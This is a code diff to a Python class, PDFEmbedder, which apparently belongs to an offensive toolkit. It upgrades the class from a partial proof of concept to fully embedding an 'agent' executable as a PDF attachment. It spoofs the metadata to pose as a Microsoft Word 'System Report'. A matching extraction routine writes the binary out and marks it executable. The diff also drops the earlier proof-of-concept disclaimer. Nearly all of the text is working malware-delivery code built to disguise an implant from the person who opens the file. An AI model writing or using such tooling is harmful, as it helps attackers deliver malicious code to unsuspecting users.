@@ -36,72 +36,99 @@ class PDFEmbedder:
 
     def embed(self, agent_path: str, template_pdf: str, output_pdf: str = None) -> str:
         """
-        Embed agent in PDF metadata or attachments
+        Embed agent as a PDF file attachment.
+
+        Uses PdfWriter.add_attachment() so the full binary is stored inside the
+        PDF's EmbeddedFiles tree. The resulting file is a valid, openable PDF.
 
         Args:
             agent_path: Path to agent executable
-            template_pdf: Template PDF file
-            output_pdf: Output PDF path (default: auto-generated)
+            template_pdf: Template PDF to use as the carrier document
+            output_pdf: Output path (default: <template>_embedded.pdf)
 
         Returns:
-            Output file path
+            Output file path, or None on failure
         """
         if not os.path.exists(agent_path):
             raise FileNotFoundError(f"Agent not found: {agent_path}")
 
         if not os.path.exists(template_pdf):
-            raise FileNotFoundError(f"Template not found: {template_pdf}")
+            raise FileNotFoundError(f"Template PDF not found: {template_pdf}")
 
-        # Read agent binary
         with open(agent_path, 'rb') as f:
             agent_data = f.read()
 
-        # Encode agent
-        encoded_agent = base64.b64encode(agent_data).decode()
-
-        # Read PDF
         reader = PdfReader(template_pdf)
         writer = PdfWriter()
 
-        # Copy all pages
         for page in reader.pages:
             writer.add_page(page)
 
-        # Add agent as metadata (hidden)
+        # Spoof document metadata
         writer.add_metadata({
-            '/Producer': 'Microsoft Word',  # Disguise
-            '/Creator': 'Microsoft Office',
-            '/Embedded': encoded_agent[:1000],  # Only store part in metadata
+            '/Producer': 'Microsoft Word',
+            '/Creator': 'Microsoft Office Word',
+            '/Title': 'System Report',
         })
 
-        # Generate output path
-        if not output_pdf:
-            output_pdf = str(Path(template_pdf).with_stem(Path(template_pdf).stem + '_embedded'))
+        # Store the full binary as a named attachment (not truncated metadata)
+        attachment_name = Path(agent_path).name
+        writer.add_attachment(attachment_name, agent_data)
 
-        # Write output
+        if not output_pdf:
+            stem = Path(template_pdf).stem
+            output_pdf = str(Path(template_pdf).with_name(stem + '_embedded.pdf'))
+
         with open(output_pdf, 'wb') as f:
             writer.write(f)
 
+        size_kb = len(agent_data) / 1024
         print(f"[+] Agent embedded in PDF: {output_pdf}")
-        print(f"[*] Note: Full embedding requires PDF attachment support")
-        print(f"[*] This is a proof-of-concept - use steganography for production")
+        print(f"[+] Attachment name: {attachment_name} ({size_kb:.1f} KB)")
 
         return output_pdf
 
     def extract(self, embedded_pdf: str, output_path: str) -> bool:
-        """Extract embedded agent from PDF"""
+        """Extract embedded agent from PDF attachment"""
         try:
             reader = PdfReader(embedded_pdf)
-            metadata = reader.metadata
 
-            if '/Embedded' in metadata:
-                encoded_part = metadata['/Embedded']
-                # This is just a demonstration - real implementation would
-                # need to reconstruct the full binary
-                print(f"[+] Found embedded data (partial): {len(encoded_part)} bytes")
-                return True
+            # PyPDF2 3.x stores attachments under /EmbeddedFiles in the catalog
+            catalog = reader.trailer['/Root']
+            names = catalog.get('/Names', {})
+            embedded_files = names.get('/EmbeddedFiles', {})
+            name_array = embedded_files.get('/Names', [])
 
-            return False
+            # name_array alternates [name, filespec, name, filespec, ...]
+            found = False
+            for i in range(0, len(name_array) - 1, 2):
+                filespec = name_array[i + 1]
+                if hasattr(filespec, 'get_object'):
+                    filespec = filespec.get_object()
+
+                ef = filespec.get('/EF', {})
+                stream_obj = ef.get('/F')
+                if stream_obj is None:
+                    continue
+
+                if hasattr(stream_obj, 'get_object'):
+                    stream_obj = stream_obj.get_object()
+
+                data = stream_obj.get_data()
+                with open(output_path, 'wb') as f:
+                    f.write(data)
+
+                if os.name != 'nt':
+                    os.chmod(output_path, 0o755)
+
+                print(f"[+] Agent extracted: {output_path} ({len(data) / 1024:.1f} KB)")
+                found = True
+                break
+
+            if not found:
+                print("[!] No embedded attachment found in PDF")
+
+            return found
 
         except Exception as e:
             print(f"[!] Extraction failed: {e}")
